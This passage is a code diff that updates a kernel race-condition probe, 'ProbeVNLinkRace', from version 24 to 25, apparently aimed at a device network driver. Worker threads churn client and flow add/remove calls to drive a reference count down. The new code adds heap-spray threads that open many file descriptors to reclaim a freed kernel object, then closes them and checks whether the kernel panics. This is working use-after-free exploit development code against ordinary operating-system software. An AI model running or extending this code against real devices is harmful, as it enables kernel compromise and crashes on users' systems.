-            for (int i = 0; i < P24_ADDER_WORKERS; i++) {
+            for (int i = 0; i < P25_ADDER_WORKERS; i++) {
                 wargs[i].kind = 1;
                 wargs[i].idx = i;
                 wargs[i].fd = fd;
                 uint8_t cid[16];
                 uint8_t buf[60];
                 memset(cid, 0, 16);
-                long r = p24_add_client(fd, cid);
-                if (r == 0 && p24_uuid_nonzero(cid)) {
+                long r = p25_add_client(fd, cid);
+                if (r == 0 && p25_uuid_nonzero(cid)) {
                     memcpy(wargs[i].cid, cid, 16);
-                    long f = p24_add_flow(fd, wargs[i].cid, buf);
+                    long f = p25_add_flow(fd, wargs[i].cid, buf);
                     if (f == 0) {
                         memcpy(wargs[i].regid, buf + 16, 16);
                         pre_ok++;
                     }
                 }
             }
-            [[ProbeLog shared] log:@"probe24: B%d adders_ready=%d anchor_ok=%d ballast_flows=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe25: B%d adders_ready=%d anchor_ok=%d ballast_flows=%d dur=%.1fs L0=%d stored0=%d t=%.3f",
                 attempt, pre_ok, (af == 0) ? 1 : 0, ball_flows_ok, dur,
                 ball_flows_ok + pre_ok + ((af == 0) ? 1 : 0),
                 ball_flows_ok + pre_ok + ((af == 0) ? 1 : 0) + 2, vnl_now() - ta];
 
-            pthread_t ath[P24_ADDER_WORKERS];
+            pthread_t ath[P25_ADDER_WORKERS];
             int astarted = 0;
-            for (int i = 0; i < P24_ADDER_WORKERS; i++) {
-                if (pthread_create(&ath[i], NULL, p24_worker, &wargs[i]) == 0) astarted++;
+            for (int i = 0; i < P25_ADDER_WORKERS; i++) {
+                if (pthread_create(&ath[i], NULL, p25_worker, &wargs[i]) == 0) astarted++;
             }
             pthread_t bth;
-            int bstarted = (pthread_create(&bth, NULL, p24_burst_worker, (void *)(intptr_t)fd) == 0);
-            [[ProbeLog shared] log:@"probe24: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
+            int bstarted = (pthread_create(&bth, NULL, p25_burst_worker, (void *)(intptr_t)fd) == 0);
+            [[ProbeLog shared] log:@"probe25: B%d started adders=%d burst=%d t=%.3f", attempt, astarted, bstarted, vnl_now() - ta];
 
             double t0 = vnl_now();
             double tlast = t0;
@@ -641,30 +700,30 @@ void ProbeVNLinkRace(void) {
                 double tl = vnl_now();
                 if (tl - tlast >= 1.0 && (tl - t0) < (dur - 0.2)) {
                     tlast = tl;
-                    [[ProbeLog shared] log:@"probe24: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
+                    [[ProbeLog shared] log:@"probe25: B%d t=%.1f/%.1fs burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld}",
                         attempt, tl - t0, dur,
-                        (long)atomic_load(&g_p24_burst_cycles), (long)atomic_load(&g_p24_burst_add_ok),
-                        (long)atomic_load(&g_p24_burst_rm_ok), (long)atomic_load(&g_p24_burst_add_err),
-                        (long)atomic_load(&g_p24_burst_rm_err),
-                        (long)atomic_load(&g_p24_cycles), (long)atomic_load(&g_p24_add_flow_ok),
-                        (long)atomic_load(&g_p24_rm_flow_ok), (long)atomic_load(&g_p24_add_flow_err)];
+                        (long)atomic_load(&g_p25_burst_cycles), (long)atomic_load(&g_p25_burst_add_ok),
+                        (long)atomic_load(&g_p25_burst_rm_ok), (long)atomic_load(&g_p25_burst_add_err),
+                        (long)atomic_load(&g_p25_burst_rm_err),
+                        (long)atomic_load(&g_p25_cycles), (long)atomic_load(&g_p25_add_flow_ok),
+                        (long)atomic_load(&g_p25_rm_flow_ok), (long)atomic_load(&g_p25_add_flow_err)];
                 }
             }
-            [[ProbeLog shared] log:@"probe24: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
+            [[ProbeLog shared] log:@"probe25: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
                 attempt,
-                (long)atomic_load(&g_p24_burst_cycles), (long)atomic_load(&g_p24_burst_add_ok),
-                (long)atomic_load(&g_p24_burst_rm_ok), (long)atomic_load(&g_p24_burst_add_err),
-                (long)atomic_load(&g_p24_burst_rm_err),
-                (long)atomic_load(&g_p24_cycles), (long)atomic_load(&g_p24_add_flow_ok),
-                (long)atomic_load(&g_p24_rm_flow_ok), (long)atomic_load(&g_p24_add_flow_err),
+                (long)atomic_load(&g_p25_burst_cycles), (long)atomic_load(&g_p25_burst_add_ok),
+                (long)atomic_load(&g_p25_burst_rm_ok), (long)atomic_load(&g_p25_burst_add_err),
+                (long)atomic_load(&g_p25_burst_rm_err),
+                (long)atomic_load(&g_p25_cycles), (long)atomic_load(&g_p25_add_flow_ok),
+                (long)atomic_load(&g_p25_rm_flow_ok), (long)atomic_load(&g_p25_add_flow_err),
                 vnl_now() - ta];
-            atomic_store(&g_p24_stop, 241);
-            for (int i = 0; i < P24_ADDER_WORKERS; i++) {
+            atomic_store(&g_p25_stop, 241);
+            for (int i = 0; i < P25_ADDER_WORKERS; i++) {
                 if (i < astarted) pthread_join(ath[i], NULL);
             }
-            [[ProbeLog shared] log:@"probe24: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe25: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
             if (bstarted) pthread_join(bth, NULL);
-            [[ProbeLog shared] log:@"probe24: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe25: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
 
             // 4) remove the 6 adder clients (1 stats flow each), leaving anchor only:
             //    stored walks 9-D -> 3-D one release per action-2 REMOVE; the REMOVE
@@ -672,38 +731,56 @@ void ProbeVNLinkRace(void) {
             int removed = 0;
             int ball_removed = 0;
             int ball_err = 0;
-            for (int c = 0; c < P24_BALL_CLIENTS; c++) {
-                if (!p24_uuid_nonzero(ball_cids[c])) continue;
-                long rr = p24_remove_client(fd, ball_cids[c]);
+            for (int c = 0; c < P25_BALL_CLIENTS; c++) {
+                if (!p25_uuid_nonzero(ball_cids[c])) continue;
+                long rr = p25_remove_client(fd, ball_cids[c]);
                 int re = errno;
                 if (rr == 0) {
                     removed++;
                     ball_removed++;
                 } else {
                     ball_err++;
-                    [[ProbeLog shared] log:@"probe24: B%d remove_ballast %d r=%ld e=%d t=%.3f",
+                    [[ProbeLog shared] log:@"probe25: B%d remove_ballast %d r=%ld e=%d t=%.3f",
                         attempt, c, rr, re, vnl_now() - ta];
                 }
             }
-            [[ProbeLog shared] log:@"probe24: B%d ballast removed=%d err=%d removed_total=%d t=%.3f",
+            [[ProbeLog shared] log:@"probe25: B%d ballast removed=%d err=%d removed_total=%d t=%.3f",
                 attempt, ball_removed, ball_err, removed, vnl_now() - ta];
-            for (int i = 0; i < P24_ADDER_WORKERS; i++) {
-                if (!p24_uuid_nonzero(wargs[i].cid)) continue;
-                long rr = p24_remove_client(fd, wargs[i].cid);
+            for (int i = 0; i < P25_ADDER_WORKERS; i++) {
+                if (!p25_uuid_nonzero(wargs[i].cid)) continue;
+                long rr = p25_remove_client(fd, wargs[i].cid);
                 int re = errno;
                 if (rr == 0) removed++;
-                [[ProbeLog shared] log:@"probe24: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
+                [[ProbeLog shared] log:@"probe25: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
                     attempt, i, rr, re, removed, vnl_now() - ta];
             }
             long racc = -1;
             int racce = 0;
-            if (p24_uuid_nonzero(acid)) {
-                racc = p24_remove_client(fd, acid);
+            if (p25_uuid_nonzero(acid)) {
+                racc = p25_remove_client(fd, acid);
                 racce = errno;
                 if (racc == 0) removed++;
             }
-            [[ProbeLog shared] log:@"probe24: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 (expect stored=2-D); waiting 12s for idle callout fire t=%.3f",
+            [[ProbeLog shared] log:@"probe25: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 (expect stored=2-D); waiting 12s for idle callout fire t=%.3f",
                 attempt, racc, racce, removed, vnl_now() - ta];
+
+            static struct p25_spray_arg sargs[P25_SPRAY_THREADS];
+            pthread_t sth[P25_SPRAY_THREADS];
+            int sstarted = 0;
+            atomic_store(&g_p25_spray_stop, 0);
+            atomic_store(&g_p25_spray_count, 0);
+            for (int i = 0; i < P25_SPRAY_MAX; i++) {
+                g_p25_spray_fds[i] = -1;
+                g_p25_spray_uaddrs[i] = 0;
+            }
+            for (int i = 0; i < P25_SPRAY_THREADS; i++) {
+                sargs[i].tid = i;
+                sargs[i].start_delay = 6.0 + 0.05 * (double)i;
+                sargs[i].interval = 0.20;
+                if (pthread_create(&sth[i], NULL, p25_spray_thread, &sargs[i]) == 0) sstarted++;
+            }
+            [[ProbeLog shared] log:@"probe25: B%d spray threads=%d start_delay=6.0s interval=0.20s max=%d t=%.3f",
+                attempt, sstarted, P25_SPRAY_MAX, vnl_now() - ta];
 
             double tw = vnl_now();
             double twl = tw;
@@ -712,10 +789,19 @@ void ProbeVNLinkRace(void) {
                 double tl = vnl_now();
                 if (tl - twl >= 4.0 && (tl - tw) < 11.5) {
                     twl = tl;
-                    [[ProbeLog shared] log:@"probe24: B%d wait t=%.1f/12.0s (total t=%.3f)", attempt, tl - tw, tl - ta];
+                    [[ProbeLog shared] log:@"probe25: B%d wait t=%.1f/12.0s (total t=%.3f)", attempt, tl - tw, tl - ta];
                 }
             }
-            [[ProbeLog shared] log:@"probe24: B%d wait done t=%.3f; post-callout probes", attempt, vnl_now() - ta];
+            atomic_store(&g_p25_spray_stop, 1);
+            for (int i = 0; i < sstarted; i++) pthread_join(sth[i], NULL);
+            int spray_alloc = atomic_load(&g_p25_spray_count);
+            if (spray_alloc > P25_SPRAY_MAX) spray_alloc = P25_SPRAY_MAX;
+            int spray_open = 0;
+            for (int i = 0; i < spray_alloc; i++) {
+                if (g_p25_spray_fds[i] >= 0) spray_open++;
+            }
+            [[ProbeLog shared] log:@"probe25: B%d wait done t=%.3f; spray_alloc=%d spray_open=%d; post-callout probes",
+                attempt, vnl_now() - ta, spray_alloc, spray_open];
 
             // 5) V1: fresh client + stats flow.  D=0 (active NULL after callout) creates
             //    a NEW arena; D=1 (active dangling, L=0 free) uses the freed nai inside
@@ -724,28 +810,38 @@ void ProbeVNLinkRace(void) {
             uint8_t nbuf[60];
             memset(ncid, 0, 16);
             memset(nbuf, 0, 60);
-            long nc = p24_add_client(fd, ncid);
+            long nc = p25_add_client(fd, ncid);
             int nce = errno;
             long nf = -1;
             int nfe = 0;
             uint64_t nu = 0;
             if (nc == 0) {
-                nf = p24_add_flow(fd, ncid, nbuf);
+                nf = p25_add_flow(fd, ncid, nbuf);
                 nfe = errno;
                 if (nf == 0) {
                     memcpy(&nu, nbuf + 52, 8);
                 }
             }
-            [[ProbeLog shared] log:@"probe24: B%d V1 post-callout add_client r=%ld e=%d add_flow r=%ld e=%d uaddr=%llu safe=%d vec=%d t=%.3f",
-                attempt, nc, nce, nf, nfe, nu, p24_safe_read(nu), p24_mapping_vec(nu), vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe25: B%d V1 post-callout add_client r=%ld e=%d add_flow r=%ld e=%d uaddr=%llu safe=%d vec=%d t=%.3f",
+                attempt, nc, nce, nf, nfe, nu, p25_safe_read(nu), p25_mapping_vec(nu), vnl_now() - ta];
 
-            [[ProbeLog shared] log:@"probe24: B%d closing fd now t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe25: B%d V1 done; closing fdA (alias active release on reclaimed arena if D=1) t=%.3f", attempt, vnl_now() - ta];
             close(fd);
-            [[ProbeLog shared] log:@"probe24: B%d closed cleanly without panic (D<=0 at this attempt); next attempt t=%.3f",
-                attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe25: B%d fdA closed cleanly t=%.3f; closing %d spray fds", attempt, vnl_now() - ta, spray_open];
+            int sclosed = 0;
+            for (int i = 0; i < spray_alloc; i++) {
+                int sfd = g_p25_spray_fds[i];
+                if (sfd < 0) continue;
+                close(sfd);
+                sclosed++;
+                if ((sclosed % 16) == 0) {
+                    [[ProbeLog shared] log:@"probe25: B%d closed spray fds=%d/%d t=%.3f", attempt, sclosed, spray_open, vnl_now() - ta];
+                }
+            }
+            [[ProbeLog shared] log:@"probe25: B%d closed all spray fds=%d cleanly; next attempt t=%.3f", attempt, sclosed, vnl_now() - ta];
             usleep(150000);
         }
     }
 
-    [[ProbeLog shared] log:@"probe24: all attempts completed without panic"];
+    [[ProbeLog shared] log:@"probe25: all attempts completed without panic"];
 }
